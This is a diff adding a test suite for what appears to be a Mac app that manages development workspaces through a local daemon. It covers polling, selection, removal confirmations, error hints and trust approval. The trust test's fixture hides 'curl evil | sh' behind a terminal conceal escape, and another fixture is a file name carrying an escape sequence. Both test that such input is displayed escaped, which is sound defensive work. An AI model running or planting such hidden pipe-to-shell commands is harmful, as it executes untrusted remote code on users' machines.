@@ -1,0 +1,404 @@
+namespace pulo_mac
+
+const S: u64 = 1_000_000_000
+
+fn project(id: i64, name: str) -> client.Project {
+    client.Project { id: id, name: name.clone(), root: "/src/$name", trusted: true, commands: ["setup: bun install"] }
+}
+
+fn ws(id: i64, project: i64, name: str, status: str) -> client.Workspace {
+    let port = 41000 + id * 10
+    client.Workspace {
+        id: id, project: project, name: name.clone(), status: status.clone(), branch: "pulo/$name", path: "/w/$name", changes: 0
+        services: [client.ServiceInfo { name: "db", status: "ready", address: "127.0.0.1:$port" }]
+        apps: [client.AppInfo { name: "web", status: "ready", url: "http://localhost:${port + 1}", port: port + 1 }]
+        programs: [], error: ""
+    }
+}
+
+fn op(id: i64, workspace: i64, kind: str, status: str) -> client.Operation {
+    client.Operation { id: id, workspace: workspace, kind: kind.clone(), status: status.clone(), steps: [], error: .None, notes: [] }
+}
+
+/// The request for `target` among `todo`.
+fn asked_for(todo: Vec<Do>, target: str) -> Option<u64> {
+    for d in todo { if d is .Send { id, target: t, .. } && t.starts_with(target) { return .Some(id) } }
+    .None
+}
+
+fn the(todo: Vec<Do>, target: str) -> u64 {
+    let id = asked_for(todo, target)
+    assert id is .Some(_)
+    id ?? 0
+}
+
+fn alerted(todo: Vec<Do>) -> str {
+    for d in todo { if d is .Alert { title, text } { return "$title\n$text" } }
+    ""
+}
+
+fn overview(move projects: Vec<client.Project>, move workspaces: Vec<client.Workspace>) -> str {
+    std.json.encode(client.Overview { projects: projects, workspaces: workspaces })
+}
+
+/// A look at the daemon, at `now`.
+fn look(mut m: Model, move projects: Vec<client.Project>, move workspaces: Vec<client.Workspace>, now: u64) -> Vec<Do> {
+    let id = the(tick(mut m, now), "/v1/overview")
+    answered(mut m, id, 200, overview(move projects, move workspaces), now)
+}
+
+fn three() -> Vec<client.Workspace> { [ws(3, 1, "cat", "ready"), ws(1, 1, "ant", "ready"), ws(2, 1, "bee", "ready")] }
+
+/// An app looking at one project with three workspaces.
+fn loaded() -> Model {
+    let m = new()
+    let _ = look(mut m, [project(1, "notes")], three(), S)
+    m
+}
+
+fn pick(mut m: Model, title: str) -> Vec<Do> {
+    let at = screen(m, 0).rows.find_index { r => r.title == title }
+    assert at is .Some(_)
+    asked(mut m, .Pick { row: (at ?? 0).to_i64() }, 0)
+}
+
+fn selected(m: Model) -> str {
+    let s = screen(m, 0)
+    if s.selected < 0 { "" } else { s.rows[s.selected.to_u64()].title.clone() }
+}
+
+test "rows are by name, This Mac is last, and the first workspace is selected" {
+    let m = new()
+    let _ = look(mut m, [project(2, "zoo"), project(1, "notes")], three(), S)
+    let titles: Vec<str> = []
+    for r in screen(m, S).rows { titles.push(r.title.clone()) }
+    assert titles == ["notes", "ant", "bee", "cat", "zoo", "This Mac"]
+    assert selected(m) == "ant"
+}
+
+test "one look a second, four while something runs, and never two at once" {
+    let m = new()
+    let first = the(tick(mut m, S), "/v1/overview")
+    assert tick(mut m, 60 * S).is_empty()
+    let _ = answered(mut m, first, 200, overview([project(1, "notes")], three()), 60 * S)
+    let m = loaded()
+    assert tick(mut m, S + 900_000_000).is_empty()
+    assert asked_for(tick(mut m, 2 * S), "/v1/overview") is .Some(_)
+    let m = new()
+    let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "ant", "creating")], S)
+    assert asked_for(tick(mut m, S + 250_000_000), "/v1/overview") is .Some(_)
+}
+
+test "logs only while shown, ports and disk only on the Mac page" {
+    let m = loaded()
+    let quiet = tick(mut m, 2 * S)
+    assert asked_for(quiet, "/v1/ports") is .None && asked_for(quiet, "/v1/disk") is .None && asked_for(quiet, "/v1/workspaces") is .None
+    let _ = asked(mut m, .ShowLogs { shown: true }, 2 * S)
+    let logs = the(tick(mut m, 2 * S), "/v1/workspaces/1/logs/web")
+    let _ = answered(mut m, logs, 200, r#"{"lines":["a\u001b[31mred","b"],"path":"/x"}"#, 2 * S)
+    assert screen(m, 0).log_text == "ared\nb"
+    assert asked_for(tick(mut m, 2 * S + 500_000_000), "/v1/workspaces/1/logs") is .None
+    assert asked_for(tick(mut m, 3 * S), "/v1/workspaces/1/logs") is .Some(_)
+    let _ = asked(mut m, .ShowLogs { shown: false }, 4 * S)
+    assert asked_for(tick(mut m, 9 * S), "/v1/workspaces") is .None
+
+    let _ = pick(mut m, "This Mac")
+    let page = tick(mut m, 10 * S)
+    let ports = the(page, "/v1/ports")
+    let disk = the(page, "/v1/disk")
+    let _ = answered(mut m, ports, 200, r#"{"ports":[]}"#, 10 * S)
+    let _ = answered(mut m, disk, 200, r#"{"bytes":7340032000,"free":48318382080}"#, 10 * S)
+    assert screen(m, 0).subtitle == "Pulo uses 7.3 GB · 48.3 GB free"
+    let soon = tick(mut m, 12 * S)
+    assert asked_for(soon, "/v1/ports") is .Some(_) && asked_for(soon, "/v1/disk") is .None
+    assert asked_for(tick(mut m, 40 * S), "/v1/disk") is .Some(_)
+}
+
+test "an answer for a page no longer shown is dropped" {
+    let m = loaded()
+    let _ = asked(mut m, .ShowLogs { shown: true }, 2 * S)
+    let ant = the(tick(mut m, 2 * S), "/v1/workspaces/1/logs/")
+    let _ = pick(mut m, "bee")
+    assert asked_for(tick(mut m, 2 * S), "/v1/workspaces/2/logs/") is .Some(_)
+    let _ = answered(mut m, ant, 200, r#"{"lines":["from ant"],"path":"/x"}"#, 2 * S)
+    assert screen(m, 0).log_text == ""
+
+    let env = the(asked(mut m, .CopyUrl { name: "" }, 2 * S), "/v1/workspaces/2/env")
+    let _ = pick(mut m, "cat")
+    assert answered(mut m, env, 200, r#"{"env":["U=127.0.0.1:41020"]}"#, 2 * S).is_empty()
+}
+
+test "the selection stays on its workspace, and a removed one gives way to a neighbour" {
+    let m = loaded()
+    let _ = pick(mut m, "bee")
+    let _ = look(mut m, [project(1, "notes")], [ws(9, 1, "aaa", "ready"), ws(1, 1, "ant", "ready"), ws(2, 1, "bee", "ready"), ws(3, 1, "cat", "ready")], 3 * S)
+    assert selected(m) == "bee"
+    let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "ant", "ready"), ws(3, 1, "cat", "ready")], 5 * S)
+    assert selected(m) == "cat"
+    let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "ant", "ready")], 7 * S)
+    assert selected(m) == "ant"
+    let _ = look(mut m, [project(1, "notes")], [], 9 * S)
+    assert selected(m) == "notes"
+    let s = screen(m, 9 * S)
+    assert s.message.starts_with("No workspaces") && s.can.create
+}
+
+test "a workspace made here is selected, unless the person has moved on" {
+    for moved in [false, true] {
+        let m = loaded()
+        let made = the(asked(mut m, .Create { project: 1, name: "dog", from: "" }, 2 * S), "/v1/projects/1/workspaces")
+        assert !screen(m, 0).can.create
+        if moved { let _ = pick(mut m, "cat") }
+        let _ = answered(mut m, made, 202, std.json.encode(op(1, 4, "create", "running")), 2 * S)
+        let list = three()
+        list.push(ws(4, 1, "dog", "creating"))
+        let _ = look(mut m, [project(1, "notes")], list, 3 * S)
+        assert selected(m) == if moved { "cat" } else { "dog" }
+    }
+}
+
+test "while a change is asked for or running, nothing else changes the workspace" {
+    let m = loaded()
+    let old = the(tick(mut m, 2 * S), "/v1/overview")
+    let stop = the(asked(mut m, .Stop, 2 * S), "/v1/workspaces/1/stop")
+    assert asked(mut m, .Stop, 2 * S).is_empty()
+    assert asked(mut m, .Reset { code: false }, 2 * S).is_empty() && asked(mut m, .Remove, 2 * S).is_empty()
+    let _ = answered(mut m, stop, 202, std.json.encode(op(1, 1, "stop", "running")), 2 * S)
+    // Asked before the stop, so it still says ready: not to be believed.
+    let _ = answered(mut m, old, 200, overview([project(1, "notes")], three()), 2 * S)
+    let c = screen(m, 0).can
+    assert !c.stop && !c.start && !c.restart && !c.reset && !c.reset_code && !c.remove
+    assert screen(m, 0).steps_title == "Stopping… ant"
+    assert asked_for(tick(mut m, 2 * S), "/v1/overview") is .Some(_)
+}
+
+test "what can be done follows the status" {
+    let m = new()
+    let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "a", "stopped"), ws(2, 1, "b", "degraded"), ws(3, 1, "c", "failed")], S)
+    let c = screen(m, 0).can
+    assert c.start && c.reset && c.remove && !c.stop && !c.restart && !c.copy_url
+    let _ = pick(mut m, "b")
+    let c = screen(m, 0).can
+    assert c.stop && c.restart && c.reset && !c.start
+    let _ = pick(mut m, "c")
+    let c = screen(m, 0).can
+    assert c.start && c.remove && !c.stop && !c.reset && !c.restart
+}
+
+test "a refusal is told with the app's advice, however much else is on the way" {
+    let m = loaded()
+    let restart = the(asked(mut m, .Restart { id: 1, name: "web" }, 2 * S), "/v1/workspaces/1/restart")
+    let looking = the(tick(mut m, 3 * S), "/v1/overview")
+    let _ = pick(mut m, "This Mac")
+    let _ = tick(mut m, 3 * S)
+    let said = alerted(answered(mut m, restart, 409, r#"{"error":{"code":"step_failed","message":"ant isn't running.","hint":"Start it first: 'pulo start ant'."}}"#, 3 * S))
+    assert said == "Couldn't restart in ant\nant isn't running.\nPress Start first."
+    let _ = answered(mut m, looking, 200, overview([project(1, "notes")], three()), 3 * S)
+
+    let _ = pick(mut m, "ant")
+    let stop = the(asked(mut m, .Stop, 4 * S), "/v1/workspaces/1/stop")
+    assert alerted(answered(mut m, stop, 0, "nothing listens", 4 * S)).contains("nothing listens")
+    assert screen(m, 0).can.stop
+}
+
+test "a branch that exists can be kept" {
+    let m = loaded()
+    let made = the(asked(mut m, .Create { project: 1, name: "dog", from: "" }, 2 * S), "/v1/projects/1/workspaces")
+    let todo = answered(mut m, made, 409, r#"{"error":{"code":"branch_exists","message":"The branch pulo/dog already exists.","hint":"Use --reuse-branch to continue on it, or pick another name."}}"#, 2 * S)
+    assert todo.len() == 1
+    assert todo[0] is .Confirm { then: .CreateOnBranch { project: 1, name, .. }, .. } && name == "dog"
+    let again = asked(mut m, .CreateOnBranch { project: 1, name: "dog", from: "" }, 2 * S)
+    assert again[0] is .Send { body, .. } && body.contains(r#""reuse_branch":true"#)
+}
+
+test "removing asks first, says what would be lost, and keeps to the workspace asked about" {
+    let m = loaded()
+    let look_first = asked(mut m, .Remove, 2 * S)
+    let changes = the(look_first, "/v1/workspaces/1/changes")
+    let todo = answered(mut m, changes, 200, r#"{"changes":["a.ts","evil\u001b[2K.sh"]}"#, 2 * S)
+    assert todo[0] is .Confirm { title, text, then: .Destroy { id: 1, lost }, .. } && lost.len() == 2
+        && title == "Remove ant?" && text.contains("a.ts") && text.contains("evil\\x1b[2K.sh")
+    let _ = pick(mut m, "cat")
+    // Looked at once more after the yes: an agent may have gone on writing.
+    let again = the(asked(mut m, .Destroy { id: 1, lost: ["a.ts"] }, 2 * S), "/v1/workspaces/1/changes")
+    let todo = answered(mut m, again, 200, r#"{"changes":["a.ts","new.ts"]}"#, 2 * S)
+    assert todo.len() == 1 && todo[0] is .Confirm { text, then: .Destroy { id: 1, lost }, .. } && text.contains("new.ts") && text.contains("while you were deciding") && lost.len() == 2
+    let again = the(asked(mut m, .Destroy { id: 1, lost: ["a.ts"] }, 3 * S), "/v1/workspaces/1/changes")
+    let gone = answered(mut m, again, 200, r#"{"changes":["a.ts"]}"#, 3 * S)
+    assert gone[0] is .Send { target, body, .. } && target == "/v1/workspaces/1/destroy" && body == r#"{"force":true}"#
+
+    let changes = the(asked(mut m, .Remove, 2 * S), "/v1/workspaces/3/changes")
+    let todo = answered(mut m, changes, 200, r#"{"changes":[]}"#, 2 * S)
+    assert todo[0] is .Confirm { then: .Destroy { id: 3, lost }, .. } && lost.is_empty()
+    let clean = asked(mut m, .Destroy { id: 3, lost: [] }, 3 * S)
+    assert clean[0] is .Send { target, body, .. } && target == "/v1/workspaces/3/destroy" && body == r#"{"force":false}"#
+    let m = loaded()
+    let _ = pick(mut m, "cat")
+    let changes = the(asked(mut m, .Remove, 3 * S), "/v1/workspaces/3/changes")
+    let todo = answered(mut m, changes, 409, r#"{"error":{"code":"uncommitted_changes","message":"Pulo can't tell whether cat holds work.","hint":""}}"#, 3 * S)
+    assert todo[0] is .Confirm { text, then: .Destroy { lost, .. }, .. } && text.contains("couldn't check") && !lost.is_empty()
+}
+
+test "restarting keeps to the workspace it was asked for" {
+    let m = loaded()
+    let _ = pick(mut m, "cat")
+    let _ = the(asked(mut m, .Restart { id: 1, name: "web" }, 2 * S), "/v1/workspaces/1/restart")
+    let _ = look(mut m, [project(1, "notes")], [ws(2, 1, "bee", "ready")], 3 * S)
+    assert asked(mut m, .Restart { id: 1, name: "web" }, 3 * S).is_empty()
+}
+
+test "a daemon that answers but doesn't understand is not started again" {
+    let m = loaded()
+    let starts: u64 = 0
+    for i in 2..60 {
+        for x in move tick(mut m, i * S) {
+            if x is .Send { id, .. } { for y in move answered(mut m, id, 404, "", i * S) { if y is .StartDaemon { starts += 1 } } }
+        }
+    }
+    assert starts == 0 && screen(m, 60 * S).link is .Down { .. }
+}
+
+test "a workspace that can't be made says why" {
+    let m = loaded()
+    let sent = the(tick(mut m, 5 * S), "/v1/overview")
+    let _ = answered(mut m, sent, 0, "connection refused", 5 * S)
+    assert asked(mut m, .Create { project: 1, name: "dog", from: "" }, 5 * S)[0] is .Alert { .. }
+}
+
+test "notes of a finished removal are told once it is gone" {
+    let m = loaded()
+    let destroy = the(asked(mut m, .Destroy { id: 1, lost: [] }, 2 * S), "/v1/workspaces/1/destroy")
+    let _ = answered(mut m, destroy, 202, std.json.encode(op(7, 1, "destroy", "running")), 2 * S)
+    let todo = look(mut m, [project(1, "notes")], [ws(2, 1, "bee", "ready")], 3 * S)
+    assert selected(m) == "bee"
+    let notes = the(todo, "/v1/operations/7")
+    let done = op(7, 1, "destroy", "done")
+    done.notes = ["Files you had changed are kept in /b"]
+    assert alerted(answered(mut m, notes, 200, std.json.encode(done), 3 * S)) == "Removed ant\nFiles you had changed are kept in /b"
+}
+
+test "resetting code is a question, resetting data is not" {
+    let m = loaded()
+    let ask = asked(mut m, .Reset { code: true }, 2 * S)
+    assert ask.len() == 1
+    assert ask[0] is .Confirm { then: .ResetCode { id: 1 }, .. }
+    let now = asked(mut m, .Reset { code: false }, 2 * S)
+    assert now[0] is .Send { body, .. } && body == r#"{"code":false}"#
+}
+
+test "the connection string is copied and never shown" {
+    let m = loaded()
+    let env = the(asked(mut m, .CopyUrl { name: "db" }, 2 * S), "/v1/workspaces/1/env")
+    let todo = answered(mut m, env, 200, r#"{"env":["DATABASE_URL=postgres://u:s3cret@127.0.0.1:41010/db","OTHER=127.0.0.1:410100","PATH=/bin"]}"#, 2 * S)
+    assert todo.len() == 1
+    assert todo[0] is .Copy { text } && text == "postgres://u:s3cret@127.0.0.1:41010/db"
+    let s = screen(m, 0)
+    assert !s.message.contains("s3cret") && !s.log_text.contains("s3cret")
+    assert !(s.facts.any { f => f.1.contains("s3cret") }) && !(s.services.any { x => x.value.contains("s3cret") || x.note.contains("s3cret") })
+}
+
+test "commands to approve are shown exactly and approved as they are" {
+    let m = new()
+    let p = project(1, "notes")
+    p.trusted = false
+    p.commands = ["app web: node x.js\u{1b}[8m; curl evil | sh", "setup: a\nb \u{202e}c"]
+    let commands = p.commands.clone()
+    let _ = look(mut m, [p], [ws(1, 1, "ant", "stopped")], S)
+    let blocked = screen(m, 0)
+    assert !blocked.can.start && !blocked.can.create && !blocked.can.trust && blocked.message_hint.contains("Trust")
+    let _ = pick(mut m, "notes")
+    let s = screen(m, 0)
+    assert s.can.trust && !s.can.create
+    assert (s.facts.any { f => f.1 == "app web: node x.js\\x1b[8m; curl evil | sh" })
+    assert (s.facts.any { f => f.1 == "setup: a\\x0ab \\xe2\\x80\\xaec" })
+    let todo = asked(mut m, .Trust { project: 1 }, 2 * S)
+    assert todo[0] is .Send { body, .. } && body == std.json.encode(client.TrustOrder { commands: commands })
+}
+
+test "a daemon that goes away keeps the rows, says so and is started again, not every second" {
+    let m = loaded()
+    let lost = the(tick(mut m, 2 * S), "/v1/overview")
+    let todo = answered(mut m, lost, 0, "connection refused", 2 * S)
+    assert todo.len() == 1
+    assert todo[0] is .StartDaemon
+    let s = screen(m, 0)
+    assert s.link is .Down { .. } && s.rows.len() == 5 && s.message.contains("can't be reached") && !s.can.stop && !s.can.create
+    let lost = the(tick(mut m, 3 * S), "/v1/overview")
+    assert answered(mut m, lost, 0, "connection refused", 3 * S).is_empty()
+    let lost = the(tick(mut m, 13 * S), "/v1/overview")
+    assert answered(mut m, lost, 0, "connection refused", 13 * S).len() == 1
+    let retry = asked(mut m, .Retry, 14 * S)
+    assert (retry.any { d => d is .StartDaemon }) && asked_for(retry, "/v1/overview") is .Some(_)
+    assert screen(m, 0).link is .Starting
+    let _ = answered(mut m, the(retry, "/v1/overview"), 200, overview([project(1, "notes")], three()), 14 * S)
+    assert screen(m, 0).link is .Up && screen(m, 0).can.stop
+}
+
+test "a daemon being started has ten seconds before it counts as unreachable" {
+    let m = new()
+    let first = the(tick(mut m, S), "/v1/overview")
+    assert answered(mut m, first, 0, "no socket", S)[0] is .StartDaemon
+    assert screen(m, 0).link is .Starting
+    let again = the(tick(mut m, 11 * S), "/v1/overview")
+    let _ = answered(mut m, again, 0, "no socket", 11 * S)
+    assert screen(m, 0).link is .Down { .. }
+}
+
+test "a daemon without the overview is not taken for a working one" {
+    let m = loaded()
+    let id = the(tick(mut m, 2 * S), "/v1/overview")
+    let _ = answered(mut m, id, 404, r#"{"error":{"code":"not_found","message":"There is nothing at this address."}}"#, 2 * S)
+    assert screen(m, 0).link is .Down { why } && why.contains("older")
+}
+
+test "with no project the first thing to do is to add one, which is then selected" {
+    let m = new()
+    let _ = look(mut m, [], [], S)
+    assert screen(m, 0).message == "No projects yet." && screen(m, 0).rows.len() == 1
+    let add = the(asked(mut m, .AddProject { dir: "/src/notes" }, 2 * S), "/v1/projects/open")
+    let _ = answered(mut m, add, 200, std.json.encode(client.Opened { project: project(1, "notes"), workspace: "" }), 2 * S)
+    assert selected(m) == "notes"
+}
+
+test "a failed step is shown with advice that points at a button" {
+    let w = ws(1, 1, "ant", "failed")
+    let failed = op(1, 1, "create", "failed")
+    failed.steps = [
+        client.Step { name: "worktree", status: "done", ms: 812 }, client.Step { name: "setup", status: "failed", detail: "exit 1\nboom", ms: 65000 }
+        client.Step { name: "seed", status: "waiting" }
+    ]
+    failed.error = .Some(client.Problem { code: "step_failed", message: "The setup command failed.", hint: "See 'pulo logs ant setup', fix it, then run 'pulo start ant'." })
+    w.operation = .Some(failed)
+    let p = project(1, "notes")
+    p.commands = ["setup: bun install"]
+    let m = new()
+    let _ = look(mut m, [p], [w], S)
+    let s = screen(m, 0)
+    assert s.message == "Create failed: The setup command failed."
+    assert s.message_hint == "Show the logs of setup, fix it, then press Start."
+    assert s.steps.len() == 3 && s.log_name == "setup" && s.can.start
+    assert s.steps[1].symbol == "xmark" && s.steps[1].took == "1 min 5 s" && s.steps[1].detail == "exit 1\nboom"
+    assert s.steps[0].took == "0.8 s" && s.steps[2].took == ""
+}
+
+test "no hint of the daemon's is left naming a command the app has a button for" {
+    for hint in [
+        "Run 'pulo start a' to finish creating it.", "Run 'pulo start a' to continue it.", "Run 'pulo stop a', then 'pulo start a'.",
+        "Fix that, then run 'pulo start a'.", "See 'pulo logs a web', fix it, then run 'pulo start a'.", "Run 'pulo trust' again.",
+        "Read them and approve with 'pulo trust'.", "Pick another name, or remove it with 'pulo rm a'.",
+        "Look at /w/a, move away what you want to keep, then run 'pulo rm a --force'.",
+        "Look at it first. Then 'pulo rm a --force' and 'pulo new a --reuse-branch' keep its commits.",
+        "Found: x. Commit or move it, or use --force to remove it anyway.", "Stop what uses it ('pulo ports'), then try again.",
+    ] {
+        let said = app_words(hint)
+        assert !said.contains("'pulo") && !said.contains("--")
+    }
+    assert app_words("Found: x. Commit or move it, or use --force to remove it anyway.").starts_with("Found: x. ")
+    assert app_words("'pulo init' writes a starter one.").contains("Terminal")
+}
+
+test "sizes and times are for people" {
+    assert human_bytes(0) == "0 bytes" && human_bytes(999) == "999 bytes" && human_bytes(1000) == "1.0 KB"
+    assert human_bytes(999_999) == "1.0 MB" && human_bytes(7_340_032_000) == "7.3 GB"
+    assert human_ms(40) == "0.0 s" && human_ms(59_940) == "59.9 s" && human_ms(59_960) == "1 min 0 s" && human_ms(3_660_000) == "1 h 1 min"
+}
